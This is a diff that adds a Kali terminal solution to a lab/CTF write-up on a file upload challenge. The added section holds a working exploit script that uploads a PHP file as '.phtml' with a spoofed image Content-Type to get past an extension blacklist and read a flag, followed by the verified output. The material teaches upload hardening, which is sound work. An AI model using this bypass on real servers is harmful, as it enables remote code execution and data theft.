@@ -140,6 +140,44 @@ $ python3 solves/s19_upload.py
 
 **Why it works:** The blacklist knew one PHP extension, but the server executes several. Content-Type is chosen by the client and proves nothing. Safe designs rename to a random name with a fixed safe extension, store outside the web root, and serve with `Content-Disposition: attachment`.
 
+### Kali terminal solution
+
+The same lab challenge solved from a Kali Linux terminal with standard tools (verified: the script below is run by `run_all.py` and must print the flag, see `RESULTS.md`).
+
+<!-- BEGIN demo-kali s19 -->
+_File: `challenges/web/scripts/lab/solves/s19_upload.sh` (run from `solves/`)_
+
+```bash
+#!/usr/bin/env bash
+# 19 File upload from a Kali terminal: curl -F lets you choose the filename and the Content-Type independently.
+set -eu            # (no pipefail: `cmd | head` would abort on SIGPIPE)
+P=http://localhost:5007
+echo "<?php echo file_get_contents(__DIR__ . '/../upload_flag.txt'); ?>" > /tmp/wk/shell.php
+curl -s -F 'avatar=@/tmp/wk/shell.php;filename=shell.php;type=image/png' $P/upload.php; echo "   <- .php"
+curl -s -F 'avatar=@/tmp/wk/shell.php;filename=shell.phtml;type=text/plain' $P/upload.php; echo "   <- text/plain"
+curl -s -F 'avatar=@/tmp/wk/shell.php;filename=shell.phtml;type=image/png' $P/upload.php; echo "   <- .phtml + image/png"
+curl -s $P/uploads/shell.phtml | tee /tmp/wk/w19; echo
+echo "[+] FLAG: $(grep -ao 'FLAG{[^}]*}' /tmp/wk/w19 | head -1)"
+```
+<!-- END demo-kali s19 -->
+
+Output of the verified run:
+
+<!-- BEGIN demo-kali-output s19 -->
+```text
+$ bash solves/s19_upload.sh
+PHP files are not allowed
+   <- .php
+Only images allowed
+   <- text/plain
+Uploaded to /uploads/shell.phtml
+   <- .phtml + image/png
+FLAG{phtml_is_still_php}
+
+[+] FLAG: FLAG{phtml_is_still_php}
+```
+<!-- END demo-kali-output s19 -->
+
 ## Troubleshooting and advanced approaches
 
 ### Common mistakes and dead ends
